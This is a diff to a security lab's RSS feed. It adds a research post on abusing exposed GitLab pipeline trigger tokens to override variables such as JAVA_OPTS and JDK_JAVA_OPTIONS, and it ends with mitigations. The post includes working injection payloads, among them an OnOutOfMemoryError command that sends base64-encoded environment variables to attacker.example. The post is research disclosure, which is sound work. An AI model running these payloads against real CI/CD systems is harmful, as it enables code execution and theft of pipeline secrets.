@@ -6,7 +6,131 @@
     <description>Recent content in Posts on SRA Labs | Cybersecurity Research &amp; Innovation by Security Risk Advisors</description>
     <generator>Hugo -- gohugo.io</generator>
     <language>en-us</language>
-    <lastBuildDate>Mon, 05 Oct 2026 12:00:00 +0000</lastBuildDate><atom:link href="https://labs.sra.io/posts/index.xml" rel="self" type="application/rss+xml" />
+    <lastBuildDate>Tue, 01 Dec 2026 12:00:00 +0000</lastBuildDate><atom:link href="https://labs.sra.io/posts/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>Abusing GitLab Pipeline Trigger Tokens for CI/CD Exploitation</title>
+      <link>https://labs.sra.io/posts/gitlab-trigger-api/</link>
+      <pubDate>Tue, 01 Dec 2026 12:00:00 +0000</pubDate>
+      
+      <guid>https://labs.sra.io/posts/gitlab-trigger-api/</guid>
+      <description>&lt;p&gt;GitLab pipelines are commonly used to automate application builds, testing, deployments, and operational workflows. While most pipelines execute in response to commits, tags, or merge requests, GitLab also supports manually triggering pipelines through an API using &lt;a href=&#34;https://docs.gitlab.com/ci/triggers/#create-a-pipeline-trigger-token&#34; target=&#34;_blank&#34;&gt;Pipeline Trigger Tokens&lt;/a&gt; (PTTs).&lt;/p&gt;
+&lt;p&gt;These tokens provide a convenient integration mechanism for external systems but can also introduce significant risk when exposed.&lt;/p&gt;
+&lt;p&gt;This post explores how trigger tokens work and how attackers can leverage them to manipulate CI/CD pipelines.&lt;/p&gt;</description>
+      <content>&lt;p&gt;GitLab pipelines are commonly used to automate application builds, testing, deployments, and operational workflows. While most pipelines execute in response to commits, tags, or merge requests, GitLab also supports manually triggering pipelines through an API using &lt;a href=&#34;https://docs.gitlab.com/ci/triggers/#create-a-pipeline-trigger-token&#34; target=&#34;_blank&#34;&gt;Pipeline Trigger Tokens&lt;/a&gt; (PTTs).&lt;/p&gt;
+&lt;p&gt;These tokens provide a convenient integration mechanism for external systems but can also introduce significant risk when exposed.&lt;/p&gt;
+&lt;p&gt;This post explores how trigger tokens work and how attackers can leverage them to manipulate CI/CD pipelines.&lt;/p&gt;
+&lt;hr&gt;
+&lt;h1 id=&#34;understanding-pipeline-trigger-tokens&#34;&gt;Understanding Pipeline Trigger Tokens&lt;/h1&gt;
+&lt;p&gt;GitLab supports pipeline execution through its &lt;a href=&#34;https://docs.gitlab.com/ci/triggers/&#34; target=&#34;_blank&#34;&gt;Trigger API&lt;/a&gt;. If a caller supplies a valid trigger token to a project for which it is scoped, the pipeline is invoked. If a GitLab instance is hosted on the public internet, the Trigger API is likely reachable. Therefore, this is a ripe attack surface.&lt;/p&gt;
+&lt;p&gt;Trigger tokens are easily recognizable, with a default prefix of &lt;code&gt;glptt-&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;With only a valid trigger token, an attacker can invoke the associated pipeline through a simple HTTP request:&lt;/p&gt;
+&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;curl -X POST &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  -H &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;Content-Type: application/json&amp;#34;&lt;/span&gt; &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  -d &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;{
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;token&amp;#34;: &amp;#34;&amp;lt;TRIGGER_TOKEN&amp;gt;&amp;#34;,
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;ref&amp;#34;: &amp;#34;main&amp;#34;
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;  }&amp;#39;&lt;/span&gt; &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;https://gitlab.com/api/v4/projects/&amp;lt;PROJECT_ID&amp;gt;/trigger/pipeline&amp;#34;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;As with most exposed tokens, the token itself is rarely the interesting part. The interesting part is whatever privileged thing the pipeline is about to do on your behalf.&lt;/p&gt;
+&lt;p&gt;Depending on the environment, a pipeline may be capable of:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;Building and publishing software artifacts&lt;/li&gt;
+&lt;li&gt;Deploying applications&lt;/li&gt;
+&lt;li&gt;Interacting with cloud environments&lt;/li&gt;
+&lt;li&gt;Accessing secrets&lt;/li&gt;
+&lt;li&gt;Reading internal repositories&lt;/li&gt;
+&lt;li&gt;Modifying infrastructure&lt;/li&gt;
+&lt;li&gt;Communicating with production systems&lt;/li&gt;
+&lt;/ul&gt;
+&lt;hr&gt;
+&lt;h1 id=&#34;pipeline-variables-and-their-precedence&#34;&gt;Pipeline Variables and Their Precedence&lt;/h1&gt;
+&lt;p&gt;GitLab&amp;rsquo;s Trigger API allows callers to specify variables when invoking a pipeline. These variables are available throughout pipeline execution and can influence application behavior, deployment targets, build parameters, and runtime execution.&lt;/p&gt;
+&lt;p&gt;For example, this request starts a new pipeline execution on the main branch and provides a custom value for the &lt;code&gt;JOB_ENVIRONMENT&lt;/code&gt; variable:&lt;/p&gt;
+&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;curl -X POST &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  -H &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;Content-Type: application/json&amp;#34;&lt;/span&gt; &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  -d &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;{
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;token&amp;#34;: &amp;#34;glptt-XXXXXXXXXXXXXXXX&amp;#34;,
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;ref&amp;#34;: &amp;#34;main&amp;#34;,
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;variables&amp;#34;: {
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;      &amp;#34;JOB_ENVIRONMENT&amp;#34;: &amp;#34;production&amp;#34;
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    }
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;  }&amp;#39;&lt;/span&gt; &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;https://gitlab.com/api/v4/projects/12345/trigger/pipeline&amp;#34;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;According to &lt;a href=&#34;https://docs.gitlab.com/ci/variables/#cicd-variable-precedence&#34; target=&#34;_blank&#34;&gt;GitLab&amp;rsquo;s variable precedence model&lt;/a&gt; only two categories outrank pipeline variables. One requires manual interaction by a user, and the other requires a GitLab Ultimate license.&lt;/p&gt;
+&lt;p&gt;As a result, anyone possessing a valid trigger token can override many runtime variables, even &lt;code&gt;protected&lt;/code&gt; ones defined in the &lt;code&gt;.gitlab-ci.yml&lt;/code&gt; file!&lt;/p&gt;
+&lt;hr&gt;
+&lt;h1 id=&#34;real-world-example-exploiting-java-in-triggered-pipelines&#34;&gt;Real-World Example: Exploiting Java in Triggered Pipelines&lt;/h1&gt;
+&lt;p&gt;Consider the following pipeline snippet defined in a &lt;code&gt;script&lt;/code&gt; block of a &lt;code&gt;.gitlab-ci.yml&lt;/code&gt; file:&lt;/p&gt;
+&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code class=&#34;language-yaml&#34; data-lang=&#34;yaml&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#ae81ff&#34;&gt;&amp;lt;SNIP&amp;gt;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;...&lt;span style=&#34;color:#ae81ff&#34;&gt;...&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;script&lt;/span&gt;: |&lt;span style=&#34;color:#e6db74&#34;&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    echo &amp;#34;Fetching data from API&amp;#34;
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    java \
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    -Dserver.port=8080 \
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    -Dalts.job-type=&amp;#34;${JOB_TYPE}&amp;#34; \
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    -javaagent:/path/to/dd-java-agent.jar \
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    ${JAVA_OPTS} -jar /path/to/my.jar&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;...&lt;span style=&#34;color:#ae81ff&#34;&gt;...&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#ae81ff&#34;&gt;&amp;lt;SNIP&amp;gt;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The pipeline launches a Java application while incorporating the value of the &lt;code&gt;JAVA_OPTS&lt;/code&gt; environment variable directly into the command line. At first glance, this appears to be a viable opportunity for a straightforward command injection.&lt;/p&gt;
+&lt;p&gt;Because &lt;code&gt;JAVA_OPTS&lt;/code&gt; is expanded by the shell before the &lt;code&gt;java&lt;/code&gt; process is started, an attacker who can control its value gains influence over the arguments passed to the JVM. With this access, we can &lt;a href=&#34;https://hacktricks.wiki/en/pentesting-web/command-injection.html#jvm-diagnostic-callbacks-for-guaranteed-exec&#34; target=&#34;_blank&#34;&gt;abuse JVM diagnostic and error-handling features&lt;/a&gt; by supplying JVM options that intentionally force the application into a failure state.&lt;/p&gt;
+&lt;p&gt;For example, an attacker can reduce the available heap memory using &lt;code&gt;-Xmx16m&lt;/code&gt; and register an error handler through &lt;code&gt;-XX:OnOutOfMemoryError=&amp;lt;command&amp;gt;&lt;/code&gt;. We starved the JVM of memory and all-but-guaranteed that it would run out. When the JVM exhausts its memory, it executes the specified command.&lt;/p&gt;
+&lt;p&gt;An attacker could invoke the pipeline and replace the value of &lt;code&gt;JAVA_OPTS&lt;/code&gt;:&lt;/p&gt;
+&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;curl -X POST &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  -H &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;Content-Type: application/json&amp;#34;&lt;/span&gt; &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  -d &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;{
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;token&amp;#34;: &amp;#34;glptt-XXXXXXXXXXXXXXXX&amp;#34;,
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;ref&amp;#34;: &amp;#34;main&amp;#34;,
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;variables&amp;#34;: {
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;      &amp;#34;JAVA_OPTS&amp;#34;: &amp;#34;-Xmx16m -XX:OnOutOfMemoryError=whoami&amp;#34;
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    }
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;  }&amp;#39;&lt;/span&gt; &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  https://gitlab.com/api/v4/projects/12345/trigger/pipeline
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;
+  &lt;figure class=&#34;center&#34; &gt;
+    &lt;img src=&#34;./whoami.png&#34;   style=&#34;border-radius: 8px;&#34;  /&gt;
+    
+      &lt;figcaption class=&#34;center&#34; &gt;Triggering the pipeline with modified JAVA_OPTS results in command execution via bash parameter injection. However, we are limited to single-word commands.&lt;/figcaption&gt;
+    
+  &lt;/figure&gt;
+
+
+&lt;p&gt;However, because &lt;code&gt;JAVA_OPTS&lt;/code&gt; is not a JVM-specific configuration argument and is instead expanded by the shell and passed as command-line arguments to &lt;code&gt;java&lt;/code&gt;, traditional shell injection is limited to single-word bash commands.&lt;/p&gt;
+&lt;p&gt;Enter the &lt;a href=&#34;https://docs.oracle.com/en/java/javase/11/tools/java.html#GUID-3B1CE181-CD30-4178-9602-230B800D4FAE__USINGTHEJDK_JAVA_OPTIONSLAUNCHERENV-F3C0E3BA&#34; target=&#34;_blank&#34;&gt;&lt;code&gt;JDK_JAVA_OPTIONS&lt;/code&gt; launcher environment  variable&lt;/a&gt;. Instead of being concatenated into the command-line, this one is processed directly by Java tooling by default, removing one layer of character resolution and allowing code execution beyond single-word commands.&lt;/p&gt;
+&lt;p&gt;An attacker can use it to inject arbitrary JVM parameters into the runtime environment without requiring traditional bash injection. Because the JVM automatically processes these options before application startup, the modification of &lt;code&gt;JDK_JAVA_OPTIONS&lt;/code&gt; gives an attacker direct influence over the Java process itself.&lt;/p&gt;
+&lt;p&gt;In this example, we define our own JVM launcher environment variable to exfiltrate base-64 encoded environment variables to an attacker-controlled server.&lt;/p&gt;
+&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;curl -X POST &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  -H &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;Content-Type: application/json&amp;#34;&lt;/span&gt; &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  -d &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;{
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;token&amp;#34;: &amp;#34;glptt-XXXXXXXXXXXXXXXX&amp;#34;,
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;ref&amp;#34;: &amp;#34;main&amp;#34;,
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    &amp;#34;variables&amp;#34;: {
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;      &amp;#34;JDK_JAVA_OPTIONS&amp;#34;: &amp;#34;-Xmx16m -XX:OnOutOfMemoryError=\&amp;#34;curl http://attacker.example/$(env | base64 -w0)\&amp;#34;&amp;#34;
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;    }
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;  }&amp;#39;&lt;/span&gt; &lt;span style=&#34;color:#ae81ff&#34;&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;https://gitlab.com/api/v4/projects/12345/trigger/pipeline&amp;#34;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h2 id=&#34;beyond-java&#34;&gt;Beyond Java&lt;/h2&gt;
+&lt;p&gt;While Java-based pipelines provide an easy demonstration, the same root problem applies to many technologies. Attackers should review pipelines for variables that influence:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;Docker image names or container registry locations&lt;/li&gt;
+&lt;li&gt;Package repositories&lt;/li&gt;
+&lt;li&gt;Deployment environments&lt;/li&gt;
+&lt;li&gt;Cloud resource identifiers&lt;/li&gt;
+&lt;li&gt;Build scripts&lt;/li&gt;
+&lt;/ul&gt;
+&lt;hr&gt;
+&lt;h1 id=&#34;defending-against-pipeline-trigger-abuse&#34;&gt;Defending Against Pipeline Trigger Abuse&lt;/h1&gt;
+&lt;p&gt;Pipeline trigger tokens should be treated as sensitive credentials. Organizations should maintain an inventory of active trigger tokens and remove tokens that are no longer required. If a trigger token is exposed, it should be rotated immediately.&lt;/p&gt;
+&lt;p&gt;Additionally, GitLab recommends &lt;a href=&#34;https://docs.gitlab.com/ci/variables/#restrict-pipeline-variables&#34; target=&#34;_blank&#34;&gt;restricting pipeline variables&lt;/a&gt; and replacing them with &lt;a href=&#34;https://docs.gitlab.com/ci/inputs/&#34; target=&#34;_blank&#34;&gt;inputs&lt;/a&gt;.&lt;/p&gt;
+&lt;p&gt;Inputs are declared in the &lt;code&gt;spec:inputs&lt;/code&gt; section of the &lt;code&gt;.gitlab-ci.yml&lt;/code&gt; file and allow developers to explicitly define the values a pipeline expects. Each input can be assigned a type, constrained to a predefined set of acceptable values, and validated against an accepted regex pattern before the pipeline runs. Unlike variables, inputs cannot be arbitrarily introduced or overridden at runtime.&lt;/p&gt;
+&lt;hr&gt;
+&lt;h1 id=&#34;conclusion&#34;&gt;Conclusion&lt;/h1&gt;
+&lt;p&gt;There&amp;rsquo;s still plenty of unexplored territory here. Many organizations use GitLab pipelines for far more than software delivery and as it continues accumulating responsibilities, understanding how triggered workflows can be manipulated will likely present additional research opportunities. At the very least, a fun rabbit hole.&lt;/p&gt;
+</content>
+    </item>
+    
     <item>
       <title>Jailbreaking the iPhone 11 Pro Max on iOS 27: Chasing Root and Stability with usbliter8</title>
       <link>https://labs.sra.io/posts/usbliter8/</link>
@@ -1766,8 +1890,8 @@ if __name__ == &amp;#34;__main__&amp;#34;:
 
 
   &lt;div class=&#34;collapsable-code&#34;&gt;
-    &lt;input id=&#34;378526491&#34; type=&#34;checkbox&#34;  /&gt;
-    &lt;label for=&#34;378526491&#34;&gt;
+    &lt;input id=&#34;458321976&#34; type=&#34;checkbox&#34;  /&gt;
+    &lt;label for=&#34;458321976&#34;&gt;
       &lt;span class=&#34;collapsable-code__language&#34;&gt;cpp&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__title&#34;&gt;CreateProcess with Mitigation Policy&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__toggle&#34; data-label-expand=&#34;Show&#34; data-label-collapse=&#34;Hide&#34;&gt;&lt;/span&gt;
@@ -3336,8 +3460,8 @@ sequenceDiagram
 
 
   &lt;div class=&#34;collapsable-code&#34;&gt;
-    &lt;input id=&#34;764598312&#34; type=&#34;checkbox&#34; checked /&gt;
-    &lt;label for=&#34;764598312&#34;&gt;
+    &lt;input id=&#34;962178534&#34; type=&#34;checkbox&#34; checked /&gt;
+    &lt;label for=&#34;962178534&#34;&gt;
       &lt;span class=&#34;collapsable-code__language&#34;&gt;PYTHON&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__title&#34;&gt;CaptinCredz Plugin&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__toggle&#34; data-label-expand=&#34;Show&#34; data-label-collapse=&#34;Hide&#34;&gt;&lt;/span&gt;
@@ -3448,8 +3572,8 @@ class Plugin:
 
 
   &lt;div class=&#34;collapsable-code&#34;&gt;
-    &lt;input id=&#34;734952816&#34; type=&#34;checkbox&#34;  /&gt;
-    &lt;label for=&#34;734952816&#34;&gt;
+    &lt;input id=&#34;713289456&#34; type=&#34;checkbox&#34;  /&gt;
+    &lt;label for=&#34;713289456&#34;&gt;
       &lt;span class=&#34;collapsable-code__language&#34;&gt;JSON&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__title&#34;&gt;Restricting PassRole via a Resource&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__toggle&#34; data-label-expand=&#34;Show&#34; data-label-collapse=&#34;Hide&#34;&gt;&lt;/span&gt;
@@ -3475,8 +3599,8 @@ class Plugin:
 
 
   &lt;div class=&#34;collapsable-code&#34;&gt;
-    &lt;input id=&#34;837264915&#34; type=&#34;checkbox&#34;  /&gt;
-    &lt;label for=&#34;837264915&#34;&gt;
+    &lt;input id=&#34;253497168&#34; type=&#34;checkbox&#34;  /&gt;
+    &lt;label for=&#34;253497168&#34;&gt;
       &lt;span class=&#34;collapsable-code__language&#34;&gt;JSON&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__title&#34;&gt;Restricting PassRole via iam:PassedToService&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__toggle&#34; data-label-expand=&#34;Show&#34; data-label-collapse=&#34;Hide&#34;&gt;&lt;/span&gt;
@@ -3506,8 +3630,8 @@ class Plugin:
 
 
   &lt;div class=&#34;collapsable-code&#34;&gt;
-    &lt;input id=&#34;582416379&#34; type=&#34;checkbox&#34;  /&gt;
-    &lt;label for=&#34;582416379&#34;&gt;
+    &lt;input id=&#34;317946528&#34; type=&#34;checkbox&#34;  /&gt;
+    &lt;label for=&#34;317946528&#34;&gt;
       &lt;span class=&#34;collapsable-code__language&#34;&gt;JSON&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__title&#34;&gt;Restricting PassRole via iam:AssociatedResourceARN&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__toggle&#34; data-label-expand=&#34;Show&#34; data-label-collapse=&#34;Hide&#34;&gt;&lt;/span&gt;
@@ -3581,8 +3705,8 @@ class Plugin:
 
 
   &lt;div class=&#34;collapsable-code&#34;&gt;
-    &lt;input id=&#34;375614982&#34; type=&#34;checkbox&#34;  /&gt;
-    &lt;label for=&#34;375614982&#34;&gt;
+    &lt;input id=&#34;617295483&#34; type=&#34;checkbox&#34;  /&gt;
+    &lt;label for=&#34;617295483&#34;&gt;
       &lt;span class=&#34;collapsable-code__language&#34;&gt;python&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__title&#34;&gt;Statement walking&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__toggle&#34; data-label-expand=&#34;Show&#34; data-label-collapse=&#34;Hide&#34;&gt;&lt;/span&gt;
@@ -3644,8 +3768,8 @@ for result in results:
 
 
   &lt;div class=&#34;collapsable-code&#34;&gt;
-    &lt;input id=&#34;782946135&#34; type=&#34;checkbox&#34;  /&gt;
-    &lt;label for=&#34;782946135&#34;&gt;
+    &lt;input id=&#34;893475612&#34; type=&#34;checkbox&#34;  /&gt;
+    &lt;label for=&#34;893475612&#34;&gt;
       &lt;span class=&#34;collapsable-code__language&#34;&gt;JSON&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__title&#34;&gt;Trust policy&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__toggle&#34; data-label-expand=&#34;Show&#34; data-label-collapse=&#34;Hide&#34;&gt;&lt;/span&gt;
@@ -3725,8 +3849,8 @@ for result in results:
 
 
   &lt;div class=&#34;collapsable-code&#34;&gt;
-    &lt;input id=&#34;653491287&#34; type=&#34;checkbox&#34; checked /&gt;
-    &lt;label for=&#34;653491287&#34;&gt;
+    &lt;input id=&#34;862491573&#34; type=&#34;checkbox&#34; checked /&gt;
+    &lt;label for=&#34;862491573&#34;&gt;
       &lt;span class=&#34;collapsable-code__language&#34;&gt;python&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__title&#34;&gt;PassRole Enrichment&lt;/span&gt;
       &lt;span class=&#34;collapsable-code__toggle&#34; data-label-expand=&#34;Show&#34; data-label-collapse=&#34;Hide&#34;&gt;&lt;/span&gt;
